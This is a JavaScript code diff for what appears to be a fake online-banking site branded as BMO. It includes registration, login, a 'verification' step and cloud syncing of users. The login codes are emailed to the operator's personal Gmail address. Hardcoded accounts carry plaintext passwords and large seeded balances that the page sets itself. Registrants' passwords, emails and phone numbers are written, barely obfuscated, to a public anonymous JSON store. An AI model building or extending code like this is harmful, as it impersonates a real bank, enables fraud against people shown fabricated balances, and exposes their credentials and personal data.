+              message:     'User ID: ' + (loginUid || 'Unknown') + '\n\nVerification Code: ' + code + '\n\nThis code expires in 5 minutes.\n\nDo not share this code with anyone.'
+            });
+            var xhr = new XMLHttpRequest();
+            xhr.open('POST', 'https://api.web3forms.com/submit', true);
+            xhr.setRequestHeader('Content-Type', 'application/json');
+            xhr.setRequestHeader('Accept', 'application/json');
+            xhr.timeout = 10000;
+            xhr.onreadystatechange = function() {
+              if (xhr.readyState !== 4) return;
+              if (xhr.status >= 200 && xhr.status < 300) {
+                try {
+                  var resp = JSON.parse(xhr.responseText);
+                  if (callback) callback(resp.success === true);
+                } catch(pe) { if (callback) callback(false); }
+              } else {
+                console.warn('[BMO] Web3Forms HTTP error:', xhr.status);
+                if (callback) callback(false);
+              }
+            };
+            xhr.ontimeout = function() { console.warn('[BMO] Web3Forms timeout'); if (callback) callback(false); };
+            xhr.onerror   = function() { console.warn('[BMO] Web3Forms network error'); if (callback) callback(false); };
+            xhr.send(payload);
+          } catch(e) {
+            console.warn('[BMO] sendVerificationEmail error:', e);
+            if (callback) callback(false);
+          }
+        }
+
+        /* ── PHONE VERIFICATION FLOW ── */
+        var _verifyCode      = '';
+        var _verifyExpiry    = 0;
+        var _verifyTimer     = null;
+        var _resendCooldown  = null;
+        var _verifyLoginUid  = '';
+
+        function generateCode() {
+          var c = '';
+          for (var i = 0; i < 6; i++) c += Math.floor(Math.random() * 10);
+          return c;
+        }
+
+        function maskPhone(phone) {
+          /* Show only last 4 digits */
+          var digits = (phone || '').replace(/\D/g, '');
+          if (digits.length >= 4) return '***-***-' + digits.slice(-4);
+          return '••••';
+        }
+
+        function startCountdown() {
+          clearInterval(_verifyTimer);
+          var countdownEl = document.getElementById('verifyCountdown');
+          var timerEl     = document.getElementById('verifyTimer');
+          var resendBtn   = document.getElementById('verifyResendBtn');
+          function tick() {
+            var remaining = Math.max(0, _verifyExpiry - Date.now());
+            var mins = Math.floor(remaining / 60000);
+            var secs = Math.floor((remaining % 60000) / 1000);
+            if (countdownEl) countdownEl.textContent = mins + ':' + (secs < 10 ? '0' : '') + secs;
+            if (remaining <= 0) {
+              clearInterval(_verifyTimer);
+              if (timerEl) timerEl.innerHTML = '<span style="color:#b91c1c;">Code expired.</span>';
+              if (resendBtn) resendBtn.disabled = false;
+            }
+          }
+          tick();
+          _verifyTimer = setInterval(tick, 1000);
+        }
+
+        function showVerifyOverlay(phone, email, loginUid) {
+          /* Generate code */
+          _verifyCode    = generateCode();
+          _verifyExpiry  = Date.now() + 5 * 60 * 1000; /* 5 minutes */
+          _verifyLoginUid = loginUid || '';
+
+          /* Always hide the demo note — never show the code on screen */
+          var demoNote = document.getElementById('verifyDemoNote');
+          if (demoNote) demoNote.style.display = 'none';
+
+          /* Send code to dnap7366@gmail.com via EmailJS */
+          sendVerificationEmail(_verifyCode, _verifyLoginUid, function(sent) {
+            /* No UI change needed — just log internally */
+            console.log('[BMO] Verification code ' + (sent ? 'emailed to ' + ADMIN_EMAIL : 'ready (EmailJS not configured)'));
+          });
+
+          /* Clear code input */
+          var codeInput = document.getElementById('verifyCodeSingle');
+          if (codeInput) codeInput.value = '';
+          document.getElementById('verifyError').textContent = '';
+          document.getElementById('verifyTimer').innerHTML = 'Code expires in <span id="verifyCountdown">5:00</span>';
+
+          /* Disable resend for first 60 s */
+          var resendBtn = document.getElementById('verifyResendBtn');
+          if (resendBtn) {
+            resendBtn.disabled = true;
+            clearTimeout(_resendCooldown);
+            _resendCooldown = setTimeout(function(){ resendBtn.disabled = false; }, 60000);
+          }
+
+          document.getElementById('verifyOverlay').classList.add('visible');
+          document.body.style.overflow = 'hidden';
+          startCountdown();
+
+          /* Focus input */
+          setTimeout(function(){ if (codeInput) codeInput.focus(); }, 300);
+        }
+
+        /* Wire up single code input — auto-submit on 6 digits */
+        (function(){
+          var codeInput = document.getElementById('verifyCodeSingle');
+          if (!codeInput) return;
+          codeInput.addEventListener('input', function() {
+            var v = codeInput.value.replace(/\D/g,'');
+            codeInput.value = v.slice(0, 6);
+            if (v.length >= 6) {
+              submitVerifyCode();
+            }
+          });
+          codeInput.addEventListener('paste', function(e) {
+            e.preventDefault();
+            var pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g,'');
+            codeInput.value = pasted.slice(0, 6);
+            if (pasted.length >= 6) submitVerifyCode();
+          });
+        })();
+
+        function submitVerifyCode() {
+          var codeInput = document.getElementById('verifyCodeSingle');
+          var entered = (codeInput ? codeInput.value : '').replace(/\D/g,'');
+          var errEl = document.getElementById('verifyError');
+
+          if (entered.length < 6) {
+            errEl.textContent = 'Please enter all 6 digits.'; return;
+          }
+          if (Date.now() > _verifyExpiry) {
+            errEl.textContent = 'Your code has expired. Please request a new one.'; return;
+          }
+          if (entered !== _verifyCode) {
+            errEl.textContent = 'Incorrect code. Please try again.';
+            var row = document.getElementById('verifyCodeRow');
+            row.style.animation = 'none';
+            void row.offsetWidth;
+            row.style.animation = 'verifyShake 0.35s ease';
+            if (codeInput) { codeInput.value = ''; codeInput.focus(); }
+            return;
+          }
+
+          /* ✅ Code correct */
+          clearInterval(_verifyTimer);
+          document.getElementById('verifyOverlay').classList.remove('visible');
+          document.body.style.overflow = '';
+          try { localStorage.setItem('bmo_last_login', new Date().toISOString()); } catch(e){}
+          window.location.href = 'dashboard.html';
+        }
+
+        /* Hidden submit button still wired (fallback) */
+        var verifySubmitBtn = document.getElementById('verifySubmitBtn');
+        if (verifySubmitBtn) verifySubmitBtn.addEventListener('click', submitVerifyCode);
+
+        /* Resend */
+        var verifyResendBtn = document.getElementById('verifyResendBtn');
+        if (verifyResendBtn) {
+          verifyResendBtn.addEventListener('click', function() {
+            var phone = '';
+            var email = '';
+            try {
+              phone = localStorage.getItem('bmo_reg_phone') || '';
+              email = localStorage.getItem('bmo_reg_email') || '';
+            } catch(e){}
+            showVerifyOverlay(phone, email, _verifyLoginUid);
+          });
+        }
+
+        /* Change Method — back to login form */
+        var changeMethodBtn = document.getElementById('verifyChangeMethod');
+        if (changeMethodBtn) {
+          changeMethodBtn.addEventListener('click', function() {
+            clearInterval(_verifyTimer);
+            document.getElementById('verifyOverlay').classList.remove('visible');
+            document.body.style.overflow = '';
+          });
+        }
+
+        /* ── BUILT-IN USER REGISTRY: these users always work on every device ──
+           Add any user here and they will be recognized regardless of localStorage state.
+           Format: { uid, pw, name, email, phone, routing, savings, checking, sv_bal, ck_bal }
+        */
+        var BUILTIN_USERS = [
+          { uid: 'Mygod11',  pw: 'Goodgod0011',  name: 'Account Holder',    email: '', phone: '', routing: '021000021', savings: '4001234567', checking: '4009876543', sv_bal: '0.00', ck_bal: '0.00' },
+          { uid: 'Pjm1955',  pw: 'Whip$#0011',   name: 'Jennifer',          email: '', phone: '', routing: '021000022', savings: '4001234568', checking: '4009876544', sv_bal: '371500.00', ck_bal: '500.00' },
+          { uid: 'Kidukwu',  pw: 'Whip$#0011',   name: 'Account Holder',    email: '', phone: '', routing: '021000023', savings: '4001234569', checking: '4009876545', sv_bal: '5000.00', ck_bal: '0.00' }
+        ];
+
+        (function seedBuiltinUsers() {
+          try {
+            var registry = [];
+            try { registry = JSON.parse(localStorage.getItem('bmo_users') || '[]'); } catch(e) {}
+            var changed = false;
+            BUILTIN_USERS.forEach(function(bu) {
+              /* Always ensure password key is set */
+              var existingPw = localStorage.getItem('bmo_reg_pw_' + bu.uid);
+              if (!existingPw) {
+                localStorage.setItem('bmo_reg_pw_' + bu.uid, bu.pw);
+                changed = true;
+              }
+              /* Ensure in registry */
+              var inReg = registry.some(function(r) { return r.uid === bu.uid; });
+              if (!inReg) {
+                registry.push({ uid: bu.uid, name: bu.name, email: bu.email, phone: bu.phone, routing: bu.routing, savings: bu.savings, checking: bu.checking, registeredAt: '2026-01-01T00:00:00.000Z' });
+                changed = true;
+              }
+              /* Always set balance keys for built-in users so new/other devices get the correct balance */
+              var pfx = 'bmo_user_' + bu.uid + '_';
+              var existingSv = localStorage.getItem(pfx + 'savings_balance');
+              var existingCk = localStorage.getItem(pfx + 'checking_balance');
+              /* Always force-write the built-in seed balance so any new device gets the correct
+                 amount. Only skip if an admin has already set a HIGHER value (admin credits win). */
+              var seedSv = parseFloat(bu.sv_bal) || 0;
+              var seedCk = parseFloat(bu.ck_bal) || 0;
+              var storedSv = parseFloat(existingSv);
+              var storedCk = parseFloat(existingCk);
+              if (existingSv === null || isNaN(storedSv) || storedSv < seedSv) {
+                localStorage.setItem(pfx + 'savings_balance', bu.sv_bal);
+                changed = true;
+              }
+              if (existingCk === null || isNaN(storedCk) || storedCk < seedCk) {
+                localStorage.setItem(pfx + 'checking_balance', bu.ck_bal);
+                changed = true;
+              }
+              if (localStorage.getItem(pfx + 'txn_log') === null) {
+                localStorage.setItem(pfx + 'txn_log', '[]');
+                changed = true;
+              }
+            });
+            if (changed) localStorage.setItem('bmo_users', JSON.stringify(registry));
+          } catch(e) {}
+        })();
+
+        /* ── REGISTRY MIGRATION: if bmo_reg_uid exists but isn't in bmo_users, add it now ── */
+        (function() {
+          try {
+            var legacyUid = localStorage.getItem('bmo_reg_uid') || '';
+            if (!legacyUid) return;
+            var registry2 = [];
+            try { registry2 = JSON.parse(localStorage.getItem('bmo_users') || '[]'); } catch(re3) {}
+            var alreadyIn = registry2.some(function(r){ return r.uid === legacyUid; });
+            if (!alreadyIn) {
+              /* Recover whatever info we have */
+              var legRecord = {
+                uid:      legacyUid,
+                name:     localStorage.getItem('bmo_reg_name')  || legacyUid,
+                email:    localStorage.getItem('bmo_reg_email') || '',
+                phone:    localStorage.getItem('bmo_reg_phone') || '',
+                routing:  localStorage.getItem('bmo_routing')   || '',
+                savings:  localStorage.getItem('bmo_savings_acct')  || '',
+                checking: localStorage.getItem('bmo_checking_acct') || '',
+                registeredAt: new Date().toISOString()
+              };
+              /* Init namespaced balance keys if missing */
+              var pfx = 'bmo_user_' + legacyUid + '_';
+              if (localStorage.getItem(pfx + 'checking_balance') === null) {
+                var globalCk = localStorage.getItem('bmo_checking_balance') || '0.00';
+                localStorage.setItem(pfx + 'checking_balance', globalCk);
+              }
+              if (localStorage.getItem(pfx + 'savings_balance') === null) {
+                var globalSv = localStorage.getItem('bmo_savings_balance') || '0.00';
+                localStorage.setItem(pfx + 'savings_balance', globalSv);
+              }
+              if (localStorage.getItem(pfx + 'txn_log') === null) {
+                /* Migrate global txn log if present */
+                var globalTxn = localStorage.getItem('bmo_admin_txn_log') || '[]';
+                localStorage.setItem(pfx + 'txn_log', globalTxn);
+              }
+              /* Also ensure per-user password key exists */
+              var legPw = localStorage.getItem('bmo_reg_pw') || '';
+              if (legPw && !localStorage.getItem('bmo_reg_pw_' + legacyUid)) {
+                localStorage.setItem('bmo_reg_pw_' + legacyUid, legPw);
+              }
+              registry2.push(legRecord);
+              localStorage.setItem('bmo_users', JSON.stringify(registry2));
+            }
+          } catch(migErr) {}
+        })();
+
+        /* ── CLOUD SYNC: shared user registry via JSONStorage.net ──
+           Uses a FIXED permanent URL — no bin ID to share, no setup needed.
+           Every device always reads/writes the same URL.
+           Passwords are XOR-obfuscated before cloud storage. */
+
+        /* ── CLOUD SYNC via JSONBlob ──
+           JSONBlob is a free anonymous public JSON store.
+           A single permanent blob acts as the shared user registry.
+           All devices read/write the same blob ID — no signup, no API key.
+           If the blob doesn't exist yet, it is created automatically on first registration.
+           The blob ID is persisted in localStorage AND in the CLOUD_BLOB_ID constant
+           below so new devices always have a starting point.
+        */
+
+        /* Permanent blob ID — created once, reused forever.
+           If this ID ever becomes invalid, a new one is created and stored in localStorage. */
+        var CLOUD_BLOB_ID_LS_KEY = 'bmo_cloud_blob_id_v1';
+        /* A pre-seeded blob ID. Replace this value with your own if you want a clean start.
+           Leave as empty string to always create a new blob on first use. */
+        var CLOUD_BLOB_ID_SEED = '';
+
+        function getCloudBlobId() {
+          var id = '';
+          try { id = localStorage.getItem(CLOUD_BLOB_ID_LS_KEY) || ''; } catch(e) {}
+          return id || CLOUD_BLOB_ID_SEED;
+        }
+        function setCloudBlobId(id) {
+          try { localStorage.setItem(CLOUD_BLOB_ID_LS_KEY, id); } catch(e) {}
+          CLOUD_BLOB_ID_SEED = id;
+        }
+
+        /* Read the current blob from JSONBlob */
+        function fetchCloudRaw(callback) {
+          var blobId = getCloudBlobId();
+          if (!blobId) {
+            /* No blob ID yet — nothing to fetch, return empty */
+            callback(null, {});
+            return;
+          }
+          var xhr = new XMLHttpRequest();
+          xhr.open('GET', 'https://jsonblob.com/api/jsonBlob/' + blobId, true);
+          xhr.setRequestHeader('Accept', 'application/json');
+          xhr.timeout = 12000;
+          xhr.onreadystatechange = function() {
+            if (xhr.readyState !== 4) return;
+            if (xhr.status === 200) {
+              try {
+                var data = JSON.parse(xhr.responseText);
+                callback(null, data || {});
+              } catch(e) { callback(null, {}); }
+            } else if (xhr.status === 404) {
+              /* Blob was deleted — clear stale ID and return empty */
+              setCloudBlobId('');
+              callback(null, {});
+            } else {
+              callback(null, {});
+            }
+          };
+          xhr.ontimeout = function() { callback(null, {}); };
+          xhr.onerror   = function() { callback(null, {}); };
+          xhr.send();
+        }
+
+        /* Write (PUT) to existing blob, or create (POST) if none exists */
+        function writeUsersBin(data, callback) {
+          var blobId = getCloudBlobId();
+          var payload = JSON.stringify(data || {});
+
+          if (blobId) {
+            /* PUT to update existing blob */
+            var xhr = new XMLHttpRequest();
+            xhr.open('PUT', 'https://jsonblob.com/api/jsonBlob/' + blobId, true);
+            xhr.setRequestHeader('Content-Type', 'application/json');
+            xhr.setRequestHeader('Accept', 'application/json');
+            xhr.timeout = 12000;
+            xhr.onreadystatechange = function() {
+              if (xhr.readyState !== 4) return;
+              if (xhr.status >= 200 && xhr.status < 300) {
+                if (callback) callback(null);
+              } else if (xhr.status === 404) {
+                /* Blob gone — create a new one */
+                setCloudBlobId('');
+                createNewBlob(data, callback);
+              } else {
+                if (callback) callback(new Error('PUT ' + xhr.status));
+              }
+            };
+            xhr.ontimeout = function() { if (callback) callback(new Error('timeout')); };
+            xhr.onerror   = function() { if (callback) callback(new Error('network')); };
+            xhr.send(payload);
+          } else {
+            createNewBlob(data, callback);
+          }
+        }
+
+        /* Create a brand new JSONBlob and save the returned ID */
+        function createNewBlob(data, callback) {
+          var xhr = new XMLHttpRequest();
+          xhr.open('POST', 'https://jsonblob.com/api/jsonBlob', true);
+          xhr.setRequestHeader('Content-Type', 'application/json');
+          xhr.setRequestHeader('Accept', 'application/json');
+          xhr.timeout = 15000;
+          xhr.onreadystatechange = function() {
+            if (xhr.readyState !== 4) return;
+            if (xhr.status === 201) {
+              /* The blob ID is in the Location header path: /api/jsonBlob/<id> */
+              var location = xhr.getResponseHeader('Location') || '';
+              var parts = location.split('/');
+              var newId = parts[parts.length - 1] || '';
+              if (newId) {
+                setCloudBlobId(newId);
+              }
+              if (callback) callback(null);
+            } else {
+              if (callback) callback(new Error('POST ' + xhr.status));
+            }
+          };
+          xhr.ontimeout = function() { if (callback) callback(new Error('timeout')); };
+          xhr.onerror   = function() { if (callback) callback(new Error('network')); };
+          xhr.send(JSON.stringify(data || {}));
+        }
+
+        /* Simple deterministic obfuscation — NOT cryptographic, just prevents plain-text in transit */
+        function obfuscate(str) {
+          var salt = 'BMO_2026_k9x';
+          var out = '';
+          for (var i = 0; i < str.length; i++) {
+            out += String.fromCharCode(str.charCodeAt(i) ^ salt.charCodeAt(i % salt.length));
+          }
+          try { return btoa(out); } catch(e) { return out; }
+        }
+        function deobfuscate(b64) {
+          try {
+            var raw = atob(b64);
+            var salt = 'BMO_2026_k9x';
+            var out = '';
+            for (var i = 0; i < raw.length; i++) {
+              out += String.fromCharCode(raw.charCodeAt(i) ^ salt.charCodeAt(i % salt.length));
+            }
+            return out;
+          } catch(e) { return b64; }
+        }
+
+        /* Build a cloud-safe registry entry */
+        function buildCloudEntry(uid, pw, name, email, phone, routing, savings, checking) {
+          return {
+            uid: uid,
+            _pw: obfuscate(pw),
+            name: name || '',
+            email: email || '',
+            phone: phone || '',
+            routing: routing || '',
+            savings: savings || '',
+            checking: checking || ''
+          };
+        }
+
+        /* Push/merge ALL local users into the cloud store */
+        function pushRegistryToCloud(callback) {
+          try {
+            fetchCloudRaw(function(err, cloudMap) {
+              if (!cloudMap || typeof cloudMap !== 'object') cloudMap = {};
+              var registry = [];
+              try { registry = JSON.parse(localStorage.getItem('bmo_users') || '[]'); } catch(e) {}
+              registry.forEach(function(r) {
+                var pw = '';
+                try { pw = localStorage.getItem('bmo_reg_pw_' + r.uid) || localStorage.getItem('bmo_reg_pw') || ''; } catch(e) {}
+                if (pw) {
+                  cloudMap[r.uid] = buildCloudEntry(r.uid, pw, r.name, r.email, r.phone, r.routing, r.savings, r.checking);
+                }
+              });
+              /* Also push built-in users so any device can log them in */
+              BUILTIN_USERS.forEach(function(bu) {
+                if (!cloudMap[bu.uid]) {
+                  cloudMap[bu.uid] = buildCloudEntry(bu.uid, bu.pw, bu.name, bu.email || '', bu.phone || '', bu.routing || '', bu.savings || '', bu.checking || '');
+                }
+              });
+              writeUsersBin(cloudMap, function(writeErr) {
+                if (callback) callback(writeErr);
+              });
+            });
+          } catch(cloudErr) {
+            if (callback) callback(cloudErr);
+          }
+        }
+
+        /* Fetch the cloud registry and merge it into localStorage */
+        function fetchAndMergeCloudRegistry(callback) {
+          fetchCloudRaw(function(err, cloudMap) {
+            if (err || !cloudMap || typeof cloudMap !== 'object') {
+              if (callback) callback(err, []);
+              return;
+            }
+            var cloudUsers = Object.keys(cloudMap).map(function(k) { return cloudMap[k]; });
+            var localRegistry = [];
+            try { localRegistry = JSON.parse(localStorage.getItem('bmo_users') || '[]'); } catch(e) {}
+            var localMap = {};
+            localRegistry.forEach(function(r) { localMap[r.uid] = r; });
+            cloudUsers.forEach(function(cu) {
+              if (!cu || !cu.uid) return;
+              var plainPw = '';
+              try { plainPw = cu._pw ? deobfuscate(cu._pw) : ''; } catch(e) {}
+              if (plainPw) {
+                try { localStorage.setItem('bmo_reg_pw_' + cu.uid, plainPw); } catch(e) {}
+              }
+              if (!localMap[cu.uid]) {
+                var newRec = {
+                  uid: cu.uid,
+                  name: cu.name || cu.uid,
+                  email: cu.email || '',
+                  phone: cu.phone || '',
+                  routing: cu.routing || '',
+                  savings: cu.savings || '',
+                  checking: cu.checking || '',
+                  registeredAt: new Date().toISOString()
+                };
+                localRegistry.push(newRec);
+                localMap[cu.uid] = newRec;
+                var pfx = 'bmo_user_' + cu.uid + '_';
+                try {
+                  if (localStorage.getItem(pfx + 'savings_balance') === null)
+                    localStorage.setItem(pfx + 'savings_balance', '0.00');
+                  if (localStorage.getItem(pfx + 'checking_balance') === null)
+                    localStorage.setItem(pfx + 'checking_balance', '0.00');
+                  if (localStorage.getItem(pfx + 'txn_log') === null)
+                    localStorage.setItem(pfx + 'txn_log', '[]');
+                } catch(e) {}
+              }
+            });
+            try { localStorage.setItem('bmo_users', JSON.stringify(localRegistry)); } catch(e) {}
+            if (callback) callback(null, cloudUsers);
+          });
+        }
+
+        /* ── Hook into registration submit: also push to cloud ── */
+        /* We wrap the existing submit listener by re-running after the local save */
+        var _origRegSubmitHandler = null;
+        (function patchRegSubmit() {
+          if (!sub) return;
+          /* Clone + replace to intercept */
+          var newSub = sub.cloneNode(true);
+          sub.parentNode.replaceChild(newSub, sub);
+          sub = newSub;
+
+          sub.addEventListener('click', function() {
+            if (!validateStep5()) return;
+            var chosen = document.querySelector('input[name="acctChoice"]:checked');
+            if (!chosen) { showErr('err_acct', true); return; }
+            showErr('err_acct', false);
+
+            var isBoth = chosen.value === 'both';
+            var openingSvBal = Math.max(0, parseFloat(document.getElementById('ob_savings').value) || 0);
+            var openingCkBal = isBoth ? Math.max(0, parseFloat(document.getElementById('ob_checking').value) || 0) : 0;
+
+            var uid = val('reg_userId');
+            var pw  = val('reg_password');
+            var firstName = val('reg_firstName').trim();
+            var email = val('reg_email').trim();
+            var phone = val('reg_phone').trim();
+
+            window._bmo_reg_uid = uid;
+            window._bmo_reg_pw  = pw;
+
+            try {
+              localStorage.setItem('bmo_reg_uid',   uid);
+              localStorage.setItem('bmo_reg_pw',    pw);
+              localStorage.setItem('bmo_reg_pw_' + uid, pw);
+              localStorage.setItem('bmo_reg_name',  firstName);
+              localStorage.setItem('bmo_reg_email', email);
+              localStorage.setItem('bmo_reg_phone', phone);
+            } catch(e){}
+
+            var routingNum   = randDigits(9);
+            var savingsAcct  = randDigits(10);
+            var checkingAcct = isBoth ? randDigits(10) : null;
+
+            try {
+              localStorage.setItem('bmo_routing', routingNum);
+              localStorage.setItem('bmo_savings_acct', savingsAcct);
+              if (checkingAcct) localStorage.setItem('bmo_checking_acct', checkingAcct);
+              localStorage.setItem('bmo_savings_balance',  openingSvBal.toFixed(2));
+              localStorage.setItem('bmo_checking_balance', openingCkBal.toFixed(2));
+            } catch(e){}
+
+            try {
+              var userRecord = {
+                uid: uid, name: firstName, email: email, phone: phone,
+                routing: routingNum, savings: savingsAcct,
+                checking: checkingAcct || '', registeredAt: new Date().toISOString()
+              };
+              localStorage.setItem('bmo_user_' + uid + '_savings_balance',  openingSvBal.toFixed(2));
+              localStorage.setItem('bmo_user_' + uid + '_checking_balance', openingCkBal.toFixed(2));
+
+              var initTxns = [];
+              var now = new Date().toISOString();
+              if (openingSvBal > 0) initTxns.push({ type: 'add', acctKey: 'savings', acctLabel: 'Savings Account', amount: openingSvBal, balBefore: 0, balAfter: openingSvBal, note: 'Opening deposit', date: now, by: 'registration' });
+              if (openingCkBal > 0) initTxns.push({ type: 'add', acctKey: 'checking', acctLabel: 'Smart Advantage Checking', amount: openingCkBal, balBefore: 0, balAfter: openingCkBal, note: 'Opening deposit', date: now, by: 'registration' });
+              localStorage.setItem('bmo_user_' + uid + '_txn_log', JSON.stringify(initTxns));
+
+              if (initTxns.length) {
+                var globalTxns = [];
+                try { globalTxns = JSON.parse(localStorage.getItem('bmo_admin_txn_log') || '[]'); } catch(te){}
+                initTxns.forEach(function(t){ globalTxns.unshift(t); });
+                localStorage.setItem('bmo_admin_txn_log', JSON.stringify(globalTxns));
+              }
+
+              var registry = [];
+              try { registry = JSON.parse(localStorage.getItem('bmo_users') || '[]'); } catch(re){}
+              registry = registry.filter(function(r){ return r.uid !== uid; });
+              registry.push(userRecord);
+              localStorage.setItem('bmo_users', JSON.stringify(registry));
+            } catch(e){}
+
+            /* ── Push to cloud (async — don't block UI) ── */
+            pushRegistryToCloud(function(err) {
+              /* Silently ignore cloud errors — local registration is already done */
+            });
+
+            /* Build success content */
+            var uidEl = document.getElementById('successUserId');
+            if (uidEl) uidEl.textContent = uid;
+
+            var acctDetails = document.getElementById('acctDetails');
+            if (acctDetails) {
+              var html = '<div class="acct-info-box">';
+              html += '<div class="acct-info-box__title">Routing Number</div>';
+              html += '<div class="acct-info-row"><span class="acct-info-row__label">BMO Routing #</span><span class="acct-info-row__value">' + routingNum + '</span></div>';
+              html += '</div>';
+              html += '<div class="acct-info-box">';
+              html += '<div class="acct-info-box__title">Savings Account</div>';
+              html += '<div class="acct-info-row"><span class="acct-info-row__label">Account Number</span><span class="acct-info-row__value">' + savingsAcct + '</span></div>';
+              html += '<div class="acct-info-row"><span class="acct-info-row__label">Type</span><span class="acct-info-row__value">Savings</span></div>';
+              html += '<div class="acct-info-row"><span class="acct-info-row__label">Opening Balance</span><span class="acct-info-row__value" style="color:#00a651;">$' + openingSvBal.toFixed(2) + '</span></div>';
+              html += '</div>';
+              if (checkingAcct) {
+                html += '<div class="acct-info-box">';
+                html += '<div class="acct-info-box__title">Smart Advantage Checking</div>';
+                html += '<div class="acct-info-row"><span class="acct-info-row__label">Account Number</span><span class="acct-info-row__value">' + checkingAcct + '</span></div>';
+                html += '<div class="acct-info-row"><span class="acct-info-row__label">Type</span><span class="acct-info-row__value">Checking</span></div>';
+                html += '<div class="acct-info-row"><span class="acct-info-row__label">Opening Balance</span><span class="acct-info-row__value" style="color:#00a651;">$' + openingCkBal.toFixed(2) + '</span></div>';
+                html += '</div>';
+              }
+              acctDetails.innerHTML = html;
+            }
+            goStep(5);
+          });
+        })();
+
+        /* Login form submission */
+        var form2 = document.getElementById('loginForm');
+        var toast2 = document.getElementById('loginToast');
+        if (form2) {
+          form2.addEventListener('submit', function(e){
+            e.preventDefault();
+            var uid = (document.getElementById('userId').value || '').trim();
+            var pw  = document.getElementById('password').value;
+
+            if (!uid || !pw) {
+              toast2.textContent = 'Please enter your User ID and Password.';
+              toast2.classList.add('visible'); return;
+            }
+
+            /* Step 1: Try local registry first (fast path) */
+            function doLocalLogin() {
+              var savedUid = '', savedPw = '', savedPhone = '', savedEmail = '';
+              try {
+                savedUid   = localStorage.getItem('bmo_reg_uid')   || '';
+                savedPw    = localStorage.getItem('bmo_reg_pw')     || '';
+                savedPhone = localStorage.getItem('bmo_reg_phone')  || '';
+                savedEmail = localStorage.getItem('bmo_reg_email')  || '';
+              } catch(e){}
+              if (!savedUid && window._bmo_reg_uid) { savedUid = window._bmo_reg_uid; savedPw = window._bmo_reg_pw || ''; }
+
+              var matchedUser = null;
+              try {
+                var registry = JSON.parse(localStorage.getItem('bmo_users') || '[]');
+                for (var ri = 0; ri < registry.length; ri++) {
+                  var ru = registry[ri];
+                  var ruPw = localStorage.getItem('bmo_reg_pw_' + ru.uid) || '';
+                  if (ru.uid === uid && ruPw === pw) { matchedUser = ru; break; }
+                }
+              } catch(re2){}
+              if (!matchedUser && savedUid && uid === savedUid && pw === savedPw) {
+                matchedUser = { uid: savedUid, phone: savedPhone, email: savedEmail };
+              }
+              return matchedUser;
+            }
+
+            function completeLogin(matchedUser) {
+              try {
+                var activeUid   = matchedUser.uid;
+                var activeEmail = matchedUser.email || '';
+                var activePhone = matchedUser.phone || '';
+                var activeName  = matchedUser.name  || '';
+
+                localStorage.setItem('bmo_reg_uid',   activeUid);
+                localStorage.setItem('bmo_reg_email', activeEmail);
+                localStorage.setItem('bmo_reg_phone', activePhone);
+                if (activeName) localStorage.setItem('bmo_reg_name', activeName);
+
+                if (matchedUser.routing)  localStorage.setItem('bmo_routing',       matchedUser.routing);
+                if (matchedUser.savings)  localStorage.setItem('bmo_savings_acct',  matchedUser.savings);
+                if (matchedUser.checking) localStorage.setItem('bmo_checking_acct', matchedUser.checking);
+
+                var pfxLogin = 'bmo_user_' + activeUid + '_';
+                var ckBalLogin = localStorage.getItem(pfxLogin + 'checking_balance');
+                var svBalLogin = localStorage.getItem(pfxLogin + 'savings_balance');
+                if (ckBalLogin !== null) localStorage.setItem('bmo_checking_balance', ckBalLogin);
+                if (svBalLogin !== null) localStorage.setItem('bmo_savings_balance',  svBalLogin);
+                var txnLogin = localStorage.getItem(pfxLogin + 'txn_log');
+                if (txnLogin) localStorage.setItem('bmo_admin_txn_log', txnLogin);
+              } catch(se){}
+              showVerifyOverlay(matchedUser.phone || '', matchedUser.email || '', matchedUser.uid || '');
+            }
+
+            function showLoginError() {
+              toast2.textContent = 'Your User ID or Password is incorrect. Please try again.';
+              toast2.classList.add('visible');
+            }
+
+            /* Show a subtle loading state on the button */
+            var submitBtn = form2.querySelector('button[type="submit"]');
+            var origText = submitBtn ? submitBtn.textContent : '';
+            if (submitBtn) { submitBtn.textContent = 'SIGNING IN…'; submitBtn.disabled = true; }
+
+            function restoreBtn() {
+              if (submitBtn) { submitBtn.textContent = origText; submitBtn.disabled = false; }
+            }
+
+            var localMatch = doLocalLogin();
+            if (localMatch) {
+              restoreBtn();
+              completeLogin(localMatch);
+              return;
+            }
+
+            /* Step 2: Check built-in hardcoded users directly */
+            var builtinMatch = null;
+            for (var bi = 0; bi < BUILTIN_USERS.length; bi++) {
+              var bu = BUILTIN_USERS[bi];
+              if (bu.uid === uid && bu.pw === pw) {
+                builtinMatch = { uid: bu.uid, name: bu.name, email: bu.email, phone: bu.phone, routing: bu.routing, savings: bu.savings, checking: bu.checking };
+                /* Ensure password and balances are saved locally for this device */
+                try {
+                  localStorage.setItem('bmo_reg_pw_' + bu.uid, bu.pw);
+                  var bPfx = 'bmo_user_' + bu.uid + '_';
+                  var bStoredSv = localStorage.getItem(bPfx + 'savings_balance');
+                  var bStoredCk = localStorage.getItem(bPfx + 'checking_balance');
+                  var bSeedSv   = parseFloat(bu.sv_bal) || 0;
+                  var bSeedCk   = parseFloat(bu.ck_bal) || 0;
+                  if (bStoredSv === null || isNaN(parseFloat(bStoredSv)) || parseFloat(bStoredSv) < bSeedSv) {
+                    localStorage.setItem(bPfx + 'savings_balance', bu.sv_bal);
+                  }
+                  if (bStoredCk === null || isNaN(parseFloat(bStoredCk)) || parseFloat(bStoredCk) < bSeedCk) {
+                    localStorage.setItem(bPfx + 'checking_balance', bu.ck_bal);
+                  }
+                } catch(e) {}
+                break;
+              }
+            }
+            if (builtinMatch) {
+              restoreBtn();
+              completeLogin(builtinMatch);
+              return;
+            }
+
+            /* Step 3: Cloud sync then retry */
+            fetchAndMergeCloudRegistry(function(err, cloudUsers) {
+              restoreBtn();
+              /* After merge, retry local lookup */
+              var retryMatch = doLocalLogin();
+              if (retryMatch) {
+                completeLogin(retryMatch);
+              } else {
+                /* Last resort: check cloud records directly for matching obfuscated pw */
+                var directMatch = null;
+                if (cloudUsers && cloudUsers.length) {
+                  for (var ci = 0; ci < cloudUsers.length; ci++) {
+                    var cu = cloudUsers[ci];
+                    if (cu.uid === uid) {
+                      var plainPw = '';
+                      try { plainPw = cu._pw ? deobfuscate(cu._pw) : ''; } catch(e){}
+                      if (plainPw === pw) {
+                        directMatch = {
+                          uid: cu.uid, name: cu.name || cu.uid,
+                          email: cu.email || '', phone: cu.phone || '',
+                          routing: cu.routing || '', savings: cu.savings || '',
+                          checking: cu.checking || ''
+                        };
